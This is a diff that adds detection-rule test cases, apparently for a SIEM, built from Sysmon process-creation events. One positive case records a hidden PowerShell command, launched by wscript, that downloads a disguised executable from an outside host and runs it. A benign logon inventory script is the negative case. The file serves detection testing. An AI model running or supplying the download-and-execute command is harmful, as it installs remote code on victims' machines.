@@ -1,0 +1,23 @@
+cases:
+  - name: ChromeSetup.js launches hidden download-and-run PowerShell
+    log_format: json
+    location: EventChannel
+    event:
+      win:
+        system: {providerName: Microsoft-Windows-Sysmon, eventID: "1", channel: Microsoft-Windows-Sysmon/Operational, severityValue: INFORMATION, computer: CYM-DEN-W10-042.cymbal.corp}
+        eventdata:
+          image: 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe'
+          parentImage: 'C:\\Windows\\System32\\wscript.exe'
+          commandLine: "powershell.exe -NoProfile -WindowStyle Hidden -Command \"iwr 'https://static.cdn-updater-distribution.net/assets/d27e15eb.png' -OutFile $env:TEMP\\\\d27e15eb.exe; Start-Process $env:TEMP\\\\d27e15eb.exe\""
+    expect: 100060
+  - name: logon VBScript runs an inventory script
+    log_format: json
+    location: EventChannel
+    event:
+      win:
+        system: {providerName: Microsoft-Windows-Sysmon, eventID: "1", channel: Microsoft-Windows-Sysmon/Operational, severityValue: INFORMATION, computer: CYM-DEN-W10-042.cymbal.corp}
+        eventdata:
+          image: 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe'
+          parentImage: 'C:\\Windows\\System32\\wscript.exe'
+          commandLine: 'powershell.exe -NoProfile -ExecutionPolicy Bypass -File \\\\cymbal.corp\\NETLOGON\\inventory.ps1'
+    expect: null
